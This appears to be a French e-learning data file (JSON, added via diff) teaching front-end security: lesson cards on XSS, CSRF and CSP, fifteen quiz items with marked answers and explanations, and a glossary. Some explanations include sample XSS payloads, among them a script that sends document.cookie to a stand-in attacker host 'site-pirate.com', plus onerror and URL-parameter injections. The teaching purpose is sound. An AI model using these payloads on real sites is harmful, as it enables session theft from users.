@@ -1,0 +1,366 @@
+{
+  "profession": "Développeur Web Front-End",
+  "level": "avance",
+  "module": "Sécurité Front-End — XSS, CSRF, CSP",
+  "lesson": {
+    "title": "Protéger l'application contre les attaques courantes",
+    "duration_estimate_minutes": 6,
+    "cards": [
+      {
+        "card_order": 1,
+        "type": "text",
+        "content": "XSS (Cross-Site Scripting) est une faille qui permet à un attaquant d'injecter du code JavaScript malveillant dans une page, souvent via un champ de saisie utilisateur mal filtré, exécuté ensuite dans le navigateur des autres visiteurs de la page."
+      },
+      {
+        "card_order": 2,
+        "type": "text",
+        "content": "CSRF (Cross-Site Request Forgery) trompe un utilisateur déjà connecté à un site pour lui faire exécuter, à son insu, une action non désirée sur ce site (comme changer son mot de passe), en profitant du fait que son navigateur envoie automatiquement les cookies de session lors de la requête forgée."
+      },
+      {
+        "card_order": 3,
+        "type": "analogy",
+        "content": "XSS revient à glisser un message piégé dans une conversation publique, lu ensuite par tous ceux qui la consultent. CSRF ressemble plutôt à faire signer quelqu'un un document sans qu'il en lise le contenu, en profitant du fait qu'il a déjà sa carte d'identité (sa session) sur lui."
+      },
+      {
+        "card_order": 4,
+        "type": "text",
+        "content": "CSP (Content Security Policy) est un en-tête HTTP qui restreint les sources autorisées à charger des scripts, styles, images ou autres ressources sur une page, réduisant fortement l'impact d'une éventuelle injection de code malveillant, même si elle parvenait à se produire malgré les autres protections."
+      }
+    ]
+  },
+  "questions": [
+    {
+      "id_temp": "securite-frontend-001",
+      "format": "qcm",
+      "difficulty": "difficile",
+      "question_text": "Qu'est-ce qu'une attaque XSS (Cross-Site Scripting) ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Une technique d'optimisation du CSS pour accélérer le rendu d'une page.", "is_correct": false },
+        { "id": "b", "text": "L'injection de code JavaScript malveillant dans une page, exécuté ensuite dans le navigateur d'autres utilisateurs qui la consultent.", "is_correct": true },
+        { "id": "c", "text": "Une attaque qui sature un serveur de requêtes jusqu'à le rendre indisponible.", "is_correct": false },
+        { "id": "d", "text": "Un mécanisme légitime permettant de partager du code entre plusieurs sites web.", "is_correct": false }
+      ],
+      "correct_answer_explanation": "Une attaque XSS injecte du code JavaScript malveillant dans une page, généralement via un contenu utilisateur mal filtré (comme un commentaire ou un champ de recherche) qui finit par être affiché tel quel dans le HTML sans échappement approprié. Ce code s'exécute alors dans le navigateur de tout visiteur consultant cette page, avec les mêmes droits que le reste du site, permettant potentiellement de voler des cookies de session ou de rediriger l'utilisateur vers un site frauduleux.",
+      "wrong_answer_explanations": {
+        "a": "Cette description n'a aucun rapport avec une attaque de sécurité ; elle évoque plutôt une préoccupation de performance CSS, un domaine complètement différent.",
+        "c": "Une attaque qui sature un serveur de requêtes correspond plutôt à une attaque par déni de service (DoS), un type d'attaque différent de XSS.",
+        "d": "XSS n'est jamais un mécanisme légitime ; c'est précisément une faille de sécurité exploitée de façon malveillante, pas une fonctionnalité voulue du web."
+      },
+      "memory_tip": "XSS = injection de code JavaScript malveillant, exécuté dans le navigateur d'autres utilisateurs via une page mal protégée.",
+      "concept_tested": "definition_attaque_xss"
+    },
+    {
+      "id_temp": "securite-frontend-002",
+      "format": "fill_blank",
+      "difficulty": "difficile",
+      "question_text": "Complète la propriété à utiliser pour insérer du texte utilisateur de façon sûre dans le DOM, sans risque d'exécution de code malveillant.",
+      "code_snippet": "element.___ = commentaireUtilisateur;",
+      "choices": [
+        { "id": "a", "text": "innerHTML", "is_correct": false },
+        { "id": "b", "text": "textContent", "is_correct": true },
+        { "id": "c", "text": "outerHTML", "is_correct": false },
+        { "id": "d", "text": "innerText", "is_correct": false }
+      ],
+      "correct_answer_explanation": "textContent traite systématiquement tout contenu assigné comme du texte brut, sans jamais interpréter d'éventuelles balises HTML comme du code exécutable. Si commentaireUtilisateur contenait, par exemple, une balise <script> malveillante, textContent l'afficherait littéralement comme du texte inoffensif, contrairement à innerHTML qui l'interpréterait et pourrait potentiellement exécuter ce code.",
+      "wrong_answer_explanations": {
+        "a": "innerHTML interprète le contenu assigné comme du HTML actif, ce qui rend son usage risqué avec du contenu utilisateur non filtré, pouvant exécuter un script malveillant injecté.",
+        "c": "outerHTML présente le même risque qu'innerHTML, en interprétant le contenu comme du HTML actif, y compris pour remplacer l'élément lui-même.",
+        "d": "innerText, bien que traitant aussi le contenu comme du texte, a un comportement légèrement différent lié au rendu visuel (elle respecte le CSS appliqué) et reste moins standard qu'textContent pour cet usage de sécurité précis."
+      },
+      "memory_tip": "textContent traite toujours le contenu comme du texte brut, jamais comme du HTML actif, ce qui le rend sûr face au contenu utilisateur.",
+      "concept_tested": "textcontent_protection_contre_xss"
+    },
+    {
+      "id_temp": "securite-frontend-003",
+      "format": "vrai_faux",
+      "difficulty": "difficile",
+      "question_text": "Affirmation : une attaque CSRF exploite le fait que le navigateur d'un utilisateur déjà connecté envoie automatiquement ses cookies de session, même pour une requête déclenchée depuis un site tiers malveillant.",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Vrai", "is_correct": true },
+        { "id": "b", "text": "Faux", "is_correct": false }
+      ],
+      "correct_answer_explanation": "L'affirmation est vraie. Si un utilisateur est connecté à un site A et visite ensuite un site B malveillant contenant un formulaire caché ou un lien piégé pointant vers le site A, le navigateur envoie automatiquement les cookies de session du site A avec cette requête forgée, car c'est le comportement normal du navigateur pour toute requête vers ce domaine, peu importe son origine réelle. Le site A, recevant une requête avec des cookies de session valides, peut alors exécuter l'action demandée en pensant qu'elle vient légitimement de l'utilisateur.",
+      "wrong_answer_explanations": {
+        "b": "Cette réponse ignorerait précisément le mécanisme central exploité par une attaque CSRF, basé sur cet envoi automatique de cookies par le navigateur, indépendamment de l'origine réelle de la requête."
+      },
+      "memory_tip": "CSRF exploite l'envoi automatique des cookies de session par le navigateur, même pour une requête forgée depuis un site tiers malveillant.",
+      "concept_tested": "mecanisme_csrf_cookies_automatiques"
+    },
+    {
+      "id_temp": "securite-frontend-004",
+      "format": "bug_hunting",
+      "difficulty": "difficile",
+      "question_text": "Ce code affichant les commentaires des visiteurs expose le site à une faille XSS. Sur quelle ligne se trouve le problème ?",
+      "code_snippet": "1: function afficherCommentaire(texteUtilisateur) {\n2:   const conteneur = document.querySelector(\"#commentaires\");\n3:   conteneur.innerHTML += `<p>${texteUtilisateur}</p>`;\n4: }",
+      "choices": [
+        { "id": "a", "text": "Ligne 1", "is_correct": false },
+        { "id": "b", "text": "Ligne 2", "is_correct": false },
+        { "id": "c", "text": "Ligne 3 : le texte de l'utilisateur est inséré directement via innerHTML, sans échappement, permettant l'exécution d'un code malveillant s'il contient une balise <script>.", "is_correct": true },
+        { "id": "d", "text": "Aucune ligne, ce code est parfaitement sûr.", "is_correct": false }
+      ],
+      "correct_answer_explanation": "La ligne 3 insère texteUtilisateur directement dans le HTML via innerHTML, sans aucun échappement ni filtrage préalable. Si un visiteur malveillant soumet un commentaire contenant, par exemple, <script>document.location='https://site-pirate.com/vol?cookie='+document.cookie</script>, ce code s'exécuterait dans le navigateur de tout autre visiteur consultant cette page, potentiellement volant ses cookies de session. La correction consiste à utiliser textContent pour le texte du commentaire, ou à échapper rigoureusement les caractères spéciaux HTML avant toute insertion via innerHTML.",
+      "wrong_answer_explanations": {
+        "a": "La signature de la fonction, recevant le texte utilisateur en paramètre, est correcte en elle-même ; le problème vient de la façon dont ce texte est ensuite utilisé.",
+        "b": "La sélection du conteneur des commentaires est correcte, ce n'est pas la source de la faille.",
+        "d": "Ce code présente bel et bien une vulnérabilité XSS réelle et classique, qu'il est important de corriger avant toute mise en production."
+      },
+      "memory_tip": "Insérer du contenu utilisateur non filtré via innerHTML est l'une des causes les plus fréquentes de failles XSS dans une application web.",
+      "concept_tested": "faille_xss_innerhtml_commentaire_utilisateur"
+    },
+    {
+      "id_temp": "securite-frontend-005",
+      "format": "match_pairs",
+      "difficulty": "difficile",
+      "question_text": "Associe chaque menace de sécurité à sa description.",
+      "code_snippet": null,
+      "pairs": [
+        { "left": "XSS", "right": "Injection de code JavaScript malveillant exécuté dans le navigateur d'autres utilisateurs" },
+        { "left": "CSRF", "right": "Exploitation de la session active d'un utilisateur pour lui faire exécuter une action non désirée" },
+        { "left": "CSP", "right": "En-tête HTTP qui restreint les sources autorisées à charger des ressources sur la page" },
+        { "left": "Injection SQL", "right": "Insertion de code SQL malveillant dans une requête de base de données côté serveur" }
+      ],
+      "correct_answer_explanation": "Ces quatre notions couvrent des menaces et protections fondamentales de la sécurité web. XSS et l'injection SQL sont des techniques d'attaque par injection de code, ciblant respectivement le navigateur client et la base de données serveur. CSRF exploite la confiance qu'un site accorde à une session déjà authentifiée. CSP, à l'inverse des trois autres qui sont des menaces, est une mesure de protection active que le développeur met en place pour limiter l'impact potentiel d'une injection.",
+      "wrong_answer_explanations": {},
+      "memory_tip": "XSS et injection SQL sont des attaques par injection de code (côté client ou serveur) ; CSP est une protection, pas une menace.",
+      "concept_tested": "correspondance_menaces_protections_securite"
+    },
+    {
+      "id_temp": "securite-frontend-006",
+      "format": "spot_output",
+      "difficulty": "difficile",
+      "question_text": "Un site définit l'en-tête Content-Security-Policy: script-src 'self';. Que se passe-t-il si la page tente de charger un script depuis un domaine externe non autorisé ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Le script externe se charge normalement, CSP n'affecte que les styles CSS, jamais les scripts.", "is_correct": false },
+        { "id": "b", "text": "La page entière refuse de se charger à cause de cette tentative.", "is_correct": false },
+        { "id": "c", "text": "Le navigateur bloque le chargement de ce script externe et signale généralement une violation de la politique de sécurité dans la console.", "is_correct": true },
+        { "id": "d", "text": "Le script est automatiquement redirigé vers une version locale du même fichier.", "is_correct": false }
+      ],
+      "correct_answer_explanation": "script-src 'self' indique explicitement que seuls les scripts provenant du même domaine que la page ('self') sont autorisés à s'exécuter. Toute tentative de chargement d'un script depuis un domaine externe non listé dans cette politique est bloquée par le navigateur, qui affiche généralement une erreur explicite dans la console des outils de développement, signalant la violation de la politique CSP configurée.",
+      "wrong_answer_explanations": {
+        "a": "CSP peut effectivement contrôler les scripts, via la directive script-src spécifiquement dédiée à cet usage, contrairement à cette affirmation.",
+        "b": "Seul le script concerné par la violation est bloqué ; le reste de la page continue de se charger et de fonctionner normalement, sans blocage global.",
+        "d": "CSP ne redirige jamais automatiquement vers une version locale d'un script ; elle se contente de bloquer purement et simplement la ressource non autorisée."
+      },
+      "memory_tip": "CSP bloque silencieusement (avec un message dans la console) toute ressource ne respectant pas la politique définie, sans affecter le reste de la page.",
+      "concept_tested": "comportement_csp_blocage_script_externe"
+    },
+    {
+      "id_temp": "securite-frontend-007",
+      "format": "qcm",
+      "difficulty": "difficile",
+      "question_text": "Pourquoi la validation et le filtrage côté client (JavaScript) ne suffisent-ils jamais à eux seuls à protéger contre une attaque XSS ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "JavaScript ne peut techniquement pas manipuler de texte, seulement des nombres.", "is_correct": false },
+        { "id": "b", "text": "Les navigateurs modernes désactivent automatiquement tout JavaScript de validation après quelques secondes.", "is_correct": false },
+        { "id": "c", "text": "La validation côté client est en réalité toujours suffisante, contrairement à une idée reçue répandue.", "is_correct": false },
+        { "id": "d", "text": "Un attaquant peut contourner totalement le code JavaScript de la page en envoyant directement une requête au serveur, sans jamais passer par le formulaire ni le filtrage prévu.", "is_correct": true }
+      ],
+      "correct_answer_explanation": "Exactement comme pour la validation de formulaire en général, tout code JavaScript exécuté dans le navigateur peut être contourné par un attaquant déterminé, qui peut envoyer une requête directement au serveur (via un outil comme curl ou une simple manipulation des outils de développement), sans jamais exécuter le JavaScript de filtrage prévu sur la page. La protection réelle contre XSS doit donc toujours inclure un échappement ou une validation côté serveur des données stockées, en plus de bonnes pratiques d'affichage sûr côté client (comme textContent).",
+      "wrong_answer_explanations": {
+        "a": "JavaScript manipule parfaitement du texte, avec de nombreuses méthodes dédiées aux chaînes de caractères ; ce n'est pas une limitation technique du langage.",
+        "b": "Aucun mécanisme de ce type n'existe dans les navigateurs modernes ; le JavaScript continue de s'exécuter normalement tant que la page reste chargée, sans désactivation automatique après un délai.",
+        "c": "C'est l'inverse : la validation côté client seule n'est jamais suffisante pour une sécurité réelle, précisément parce qu'elle reste contournable par un attaquant déterminé."
+      },
+      "memory_tip": "Toute protection côté client reste contournable ; la sécurité réelle contre XSS nécessite toujours une protection côté serveur en complément.",
+      "concept_tested": "insuffisance_protection_client_seule_xss"
+    },
+    {
+      "id_temp": "securite-frontend-008",
+      "format": "drag_drop",
+      "difficulty": "difficile",
+      "question_text": "Remets ces bonnes pratiques dans un ordre logique de mise en place d'une protection XSS pour un affichage de commentaires.",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Recevoir le commentaire saisi par l'utilisateur." },
+        { "id": "b", "text": "Valider et échapper le contenu côté serveur avant stockage en base de données." },
+        { "id": "c", "text": "Récupérer le commentaire stocké pour l'afficher sur la page." },
+        { "id": "d", "text": "Insérer le texte du commentaire via textContent plutôt qu'innerHTML." }
+      ],
+      "correct_order": ["a", "b", "c", "d"],
+      "correct_answer_explanation": "La protection contre XSS se construit à plusieurs niveaux successifs : on reçoit d'abord la saisie brute de l'utilisateur, on la valide et l'échappe rigoureusement côté serveur avant de la stocker (une étape essentielle et non contournable par un attaquant), puis, lors de l'affichage ultérieur, on privilégie une insertion sûre via textContent plutôt qu'innerHTML, ajoutant une couche de protection supplémentaire côté client.",
+      "wrong_answer_explanations": {},
+      "memory_tip": "La sécurité contre XSS se construit en couches : validation serveur avant stockage, puis insertion sûre côté client à l'affichage.",
+      "concept_tested": "construction_protection_xss_plusieurs_couches"
+    },
+    {
+      "id_temp": "securite-frontend-009",
+      "format": "fill_blank",
+      "difficulty": "difficile",
+      "question_text": "Complète le nom du jeton unique généré côté serveur, transmis dans les formulaires, et vérifié à chaque soumission pour se protéger contre le CSRF.",
+      "code_snippet": "<input type=\"hidden\" name=\"csrf____\" value=\"a1b2c3d4e5f6\">",
+      "choices": [
+        { "id": "a", "text": "token", "is_correct": true },
+        { "id": "b", "text": "password", "is_correct": false },
+        { "id": "c", "text": "session", "is_correct": false },
+        { "id": "d", "text": "cookie", "is_correct": false }
+      ],
+      "correct_answer_explanation": "Un jeton CSRF (csrf_token) est une valeur unique et imprévisible générée par le serveur pour chaque session ou formulaire, transmise avec la requête et vérifiée à la réception. Un attaquant forgeant une requête depuis un site tiers ne connaît pas ce jeton (car il n'a pas accès au HTML légitime du formulaire), donc le serveur peut détecter et rejeter les requêtes qui ne l'incluent pas correctement, contrairement aux cookies de session, envoyés automatiquement par le navigateur peu importe l'origine de la requête.",
+      "wrong_answer_explanations": {
+        "b": "Un mot de passe n'est jamais utilisé de cette façon dans un champ caché de formulaire pour cet usage de protection ; ce serait d'ailleurs une pratique de sécurité très dangereuse.",
+        "c": "Le terme technique précis pour ce mécanisme de protection est \"jeton\" (token), pas \"session\", même si le jeton est souvent lié à la session en interne.",
+        "d": "Un cookie est justement ce qui est envoyé automatiquement par le navigateur (le problème exploité par CSRF), pas la solution de protection elle-même, qui repose sur un jeton distinct non automatiquement transmis."
+      },
+      "memory_tip": "Un jeton CSRF est une valeur imprévisible que l'attaquant ne peut pas connaître, contrairement aux cookies envoyés automatiquement par le navigateur.",
+      "concept_tested": "jeton_csrf_protection_token"
+    },
+    {
+      "id_temp": "securite-frontend-010",
+      "format": "vrai_faux",
+      "difficulty": "difficile",
+      "question_text": "Affirmation : un cookie configuré avec l'attribut SameSite=Strict n'est jamais envoyé lors d'une requête initiée depuis un site tiers, ce qui aide à limiter le risque de CSRF.",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Vrai", "is_correct": true },
+        { "id": "b", "text": "Faux", "is_correct": false }
+      ],
+      "correct_answer_explanation": "L'affirmation est vraie. L'attribut SameSite=Strict sur un cookie empêche son envoi automatique lors de requêtes provenant d'un domaine différent de celui qui l'a défini, y compris pour des requêtes de navigation classiques initiées depuis un lien externe. Cela réduit considérablement l'efficacité d'une attaque CSRF, puisque le cookie de session essentiel à l'attaque n'est simplement plus transmis lors d'une requête forgée depuis un site tiers malveillant.",
+      "wrong_answer_explanations": {
+        "b": "Cette réponse ignorerait précisément le rôle protecteur de l'attribut SameSite=Strict, une mesure de sécurité moderne largement recommandée contre les attaques CSRF."
+      },
+      "memory_tip": "SameSite=Strict empêche l'envoi automatique d'un cookie lors de requêtes provenant d'un site tiers, réduisant fortement le risque de CSRF.",
+      "concept_tested": "attribut_samesite_strict_protection_csrf"
+    },
+    {
+      "id_temp": "securite-frontend-011",
+      "format": "qcm",
+      "difficulty": "difficile",
+      "question_text": "Pourquoi est-il risqué d'utiliser directement des données venant de l'utilisateur pour construire une URL de redirection, sans validation ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Les URL construites dynamiquement provoquent systématiquement une erreur de syntaxe en JavaScript.", "is_correct": false },
+        { "id": "b", "text": "Un attaquant pourrait manipuler cette URL pour rediriger l'utilisateur vers un site frauduleux qui imite l'apparence du site légitime, une technique appelée redirection ouverte (open redirect).", "is_correct": true },
+        { "id": "c", "text": "Cela ralentit uniquement le temps de chargement de la page suivante, sans autre conséquence.", "is_correct": false },
+        { "id": "d", "text": "Les navigateurs modernes bloquent automatiquement toute redirection construite dynamiquement.", "is_correct": false }
+      ],
+      "correct_answer_explanation": "Si une application redirige l'utilisateur vers une URL fournie sans validation (par exemple via un paramètre ?redirect=... dans l'adresse), un attaquant peut construire un lien qui semble provenir du site légitime mais redirige finalement vers un site frauduleux visuellement similaire, conçu pour voler des identifiants ou d'autres informations sensibles. C'est pourquoi il est recommandé de toujours valider qu'une URL de redirection reste bien interne au site, ou de n'autoriser qu'une liste précise de destinations sûres.",
+      "wrong_answer_explanations": {
+        "a": "Construire dynamiquement une URL à partir de données utilisateur est syntaxiquement valide en JavaScript ; le risque est de nature sécuritaire, pas syntaxique.",
+        "c": "Le risque réel concerne la tromperie de l'utilisateur vers un site frauduleux, pas simplement un ralentissement de performance.",
+        "d": "Les navigateurs ne bloquent pas automatiquement ce type de redirection construite dynamiquement ; c'est au développeur de valider ces URL avant de les utiliser pour éviter ce risque."
+      },
+      "memory_tip": "Une redirection ouverte permet à un attaquant de rediriger vers un site frauduleux via une URL légitime manipulée ; toujours valider les destinations de redirection.",
+      "concept_tested": "risque_redirection_ouverte_open_redirect"
+    },
+    {
+      "id_temp": "securite-frontend-012",
+      "format": "spot_output",
+      "difficulty": "difficile",
+      "question_text": "Un attaquant soumet le commentaire suivant sur un site vulnérable : <img src=\"x\" onerror=\"alert('piraté')\">. Que se passe-t-il si ce texte est inséré via innerHTML sans échappement ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "Rien ne se passe, car les balises <img> ne peuvent jamais exécuter de JavaScript, contrairement aux balises <script>.", "is_correct": false },
+        { "id": "b", "text": "Le navigateur affiche automatiquement un message d'erreur signalant une tentative d'attaque XSS.", "is_correct": false },
+        { "id": "c", "text": "L'image se charge normalement, ignorant complètement l'attribut onerror.", "is_correct": false },
+        { "id": "d", "text": "L'image tente de se charger depuis la source invalide \"x\", échoue, ce qui déclenche l'attribut onerror et exécute le code JavaScript alert('piraté').", "is_correct": true }
+      ],
+      "correct_answer_explanation": "C'est un vecteur d'attaque XSS classique et bien connu : même sans utiliser directement une balise <script> (parfois filtrée naïvement par des protections insuffisantes), un attribut d'événement comme onerror peut exécuter du JavaScript arbitraire. Ici, \"x\" n'est jamais une source d'image valide, ce qui déclenche systématiquement l'événement onerror, exécutant alert('piraté') (ou tout autre code plus malveillant dans une attaque réelle) dans le navigateur de la victime.",
+      "wrong_answer_explanations": {
+        "a": "De nombreux attributs d'événements HTML (onerror, onload, onclick, etc.) peuvent exécuter du JavaScript sur presque n'importe quelle balise, pas seulement <script> ; c'est justement ce qui rend le filtrage naïf du seul mot \"script\" insuffisant.",
+        "b": "Aucun message d'erreur natif de ce type n'est affiché automatiquement par le navigateur ; il exécute simplement le code sans avertissement particulier, sauf protection CSP active.",
+        "c": "L'attribut onerror est bel et bien pris en compte et déclenché par le navigateur dès que le chargement de l'image échoue, ce qui est précisément le cas ici avec une source invalide."
+      },
+      "memory_tip": "Des attributs d'événements comme onerror ou onload peuvent exécuter du JavaScript sur presque n'importe quelle balise, pas seulement <script>.",
+      "concept_tested": "vecteur_xss_attribut_evenement_onerror"
+    },
+    {
+      "id_temp": "securite-frontend-013",
+      "format": "qcm",
+      "difficulty": "difficile",
+      "question_text": "Pourquoi stocker un token d'authentification sensible dans localStorage est-il considéré comme plus risqué que de le stocker dans un cookie avec l'attribut HttpOnly ?",
+      "code_snippet": null,
+      "choices": [
+        { "id": "a", "text": "localStorage a une capacité de stockage plus faible qu'un cookie, rendant impossible d'y stocker un token complet.", "is_correct": false },
+        { "id": "b", "text": "localStorage est automatiquement envoyé à tous les sites visités par l'utilisateur, contrairement à un cookie limité à son domaine d'origine.", "is_correct": false },
+        { "id": "c", "text": "localStorage est accessible par n'importe quel script JavaScript exécuté sur la page, y compris un script malveillant injecté via XSS, tandis qu'un cookie HttpOnly reste totalement inaccessible depuis JavaScript.", "is_correct": true },
+        { "id": "d", "text": "Un cookie HttpOnly expire toujours plus rapidement qu'une donnée stockée dans localStorage.", "is_correct": false }
+      ],
+      "correct_answer_explanation": "L'attribut HttpOnly d'un cookie le rend totalement invisible et inaccessible depuis JavaScript, ce qui signifie qu'un script malveillant injecté via une faille XSS ne peut jamais le lire, même s'il parvient à s'exécuter sur la page. localStorage, en revanche, reste toujours lisible par n'importe quel script JavaScript s'exécutant dans le contexte de la page, y compris un script malveillant, ce qui expose directement un token qui y serait stocké en cas de faille XSS réussie.",
+      "wrong_answer_explanations": {
+        "a": "localStorage offre en réalité une capacité de stockage généralement plus importante que les cookies (plusieurs mégaoctets contre quelques kilooctets) ; ce n'est absolument pas une limitation de capacité qui justifie cette recommandation.",
+        "b": "localStorage reste toujours strictement limité à son origine (domaine) et n'est jamais partagé automatiquement avec d'autres sites, exactement comme un cookie classique limité à son domaine d'origine.",
+        "d": "La durée d'expiration d'un cookie ou d'une donnée localStorage dépend entièrement de sa configuration explicite, sans rapport avec le choix entre ces deux mécanismes de stockage."
+      },
+      "memory_tip": "Un cookie HttpOnly reste invisible pour JavaScript, protégeant un token même en cas de faille XSS ; localStorage, lui, reste toujours lisible par tout script.",
+      "concept_tested": "risque_localstorage_vs_cookie_httponly"
+    },
+    {
+      "id_temp": "securite-frontend-014",
+      "format": "match_pairs",
+      "difficulty": "difficile",
+      "question_text": "Associe chaque mesure de protection à la menace qu'elle atténue principalement.",
+      "code_snippet": null,
+      "pairs": [
+        { "left": "Utiliser textContent au lieu de innerHTML", "right": "XSS" },
+        { "left": "Jeton CSRF vérifié à chaque soumission de formulaire", "right": "CSRF" },
+        { "left": "Content-Security-Policy restreignant les sources de scripts", "right": "XSS (limitation de l'impact)" },
+        { "left": "Cookie avec attribut HttpOnly", "right": "Vol de session via XSS" }
+      ],
+      "correct_answer_explanation": "Chaque mesure de protection cible une menace précise ou en limite l'impact potentiel. textContent empêche l'exécution de code injecté directement dans l'affichage. Le jeton CSRF garantit qu'une requête provient bien du formulaire légitime, pas d'un site tiers. CSP réduit les conséquences d'une éventuelle injection réussie, en empêchant le chargement de ressources non autorisées. HttpOnly protège spécifiquement un cookie contre une lecture malveillante, même si une faille XSS parvenait à s'exécuter sur la page.",
+      "wrong_answer_explanations": {},
+      "memory_tip": "Chaque mesure de sécurité cible une menace précise ; les combiner en couches successives réduit fortement le risque global d'une application.",
+      "concept_tested": "synthese_mesures_protection_menaces"
+    },
+    {
+      "id_temp": "securite-frontend-015",
+      "format": "bug_hunting",
+      "difficulty": "difficile",
+      "question_text": "Ce formulaire de recherche affiche le terme recherché de façon vulnérable. Sur quelle ligne se trouve le problème ?",
+      "code_snippet": "1: const parametres = new URLSearchParams(window.location.search);\n2: const terme = parametres.get(\"q\");\n3: const resultatDiv = document.querySelector(\"#resultat-recherche\");\n4: resultatDiv.innerHTML = `Résultats pour : ${terme}`;",
+      "choices": [
+        { "id": "a", "text": "Ligne 1", "is_correct": false },
+        { "id": "b", "text": "Ligne 2", "is_correct": false },
+        { "id": "c", "text": "Ligne 4 : le terme de recherche, provenant directement de l'URL et donc manipulable par un attaquant, est inséré via innerHTML sans échappement.", "is_correct": true },
+        { "id": "d", "text": "Ligne 3", "is_correct": false }
+      ],
+      "correct_answer_explanation": "Le terme de recherche provient directement des paramètres de l'URL (window.location.search), qu'un attaquant peut librement manipuler en partageant un lien piégé, par exemple ?q=<script>alert('piraté')</script>. La ligne 4 insère ce terme directement via innerHTML, sans aucun échappement, ce qui permettrait l'exécution de ce code malveillant si un utilisateur cliquait sur un tel lien piégé. La correction consiste à utiliser textContent, ou à échapper rigoureusement les caractères spéciaux HTML avant l'insertion.",
+      "wrong_answer_explanations": {
+        "a": "La lecture des paramètres de l'URL avec URLSearchParams est une technique standard et correcte en elle-même.",
+        "b": "Récupérer la valeur du paramètre \"q\" est une opération normale ; le risque apparaît seulement lors de son utilisation non sécurisée plus loin.",
+        "d": "La sélection du conteneur de résultats est correcte, ce n'est pas la source de la vulnérabilité."
+      },
+      "memory_tip": "Tout paramètre d'URL est manipulable par un attaquant via un lien piégé ; ne jamais l'insérer directement via innerHTML sans échappement.",
+      "concept_tested": "xss_via_parametre_url_non_echappe"
+    }
+  ],
+  "glossary_terms": [
+    {
+      "term": "XSS (Cross-Site Scripting)",
+      "short_definition": "Faille permettant l'injection de code JavaScript malveillant, exécuté dans le navigateur d'autres utilisateurs.",
+      "concrete_example": "Un commentaire contenant <script>...</script> non filtré peut exécuter du code dans le navigateur des visiteurs."
+    },
+    {
+      "term": "CSRF (Cross-Site Request Forgery)",
+      "short_definition": "Attaque exploitant la session active d'un utilisateur pour lui faire exécuter une action non désirée sur un site.",
+      "concrete_example": "Un lien piégé sur un site tiers peut déclencher une action non voulue si l'utilisateur est déjà connecté ailleurs."
+    },
+    {
+      "term": "CSP (Content Security Policy)",
+      "short_definition": "En-tête HTTP qui restreint les sources autorisées à charger des ressources sur une page.",
+      "concrete_example": "Content-Security-Policy: script-src 'self'; n'autorise que les scripts du même domaine."
+    },
+    {
+      "term": "Jeton CSRF",
+      "short_definition": "Valeur unique et imprévisible générée par le serveur, vérifiée à chaque soumission de formulaire pour confirmer sa légitimité.",
+      "concrete_example": "Un champ caché csrf_token dans un formulaire empêche une soumission forgée depuis un site tiers."
+    },
+    {
+      "term": "SameSite (cookie)",
+      "short_definition": "Attribut de cookie qui limite son envoi automatique lors de requêtes provenant d'un domaine différent.",
+      "concrete_example": "SameSite=Strict empêche l'envoi du cookie lors d'une requête initiée depuis un site tiers, limitant le risque de CSRF."
+    },
+    {
+      "term": "HttpOnly (cookie)",
+      "short_definition": "Attribut de cookie qui le rend totalement inaccessible depuis JavaScript, protégeant contre le vol via XSS.",
+      "concrete_example": "Un token de session avec HttpOnly reste protégé même si un script malveillant s'exécute sur la page."
+    },
+    {
+      "term": "Redirection ouverte (open redirect)",
+      "short_definition": "Vulnérabilité où une URL de redirection non validée permet de rediriger vers un site frauduleux.",
+      "concrete_example": "Un lien ?redirect=https://site-pirate.com non validé peut tromper un utilisateur du site légitime."
+    }
+  ]
+}
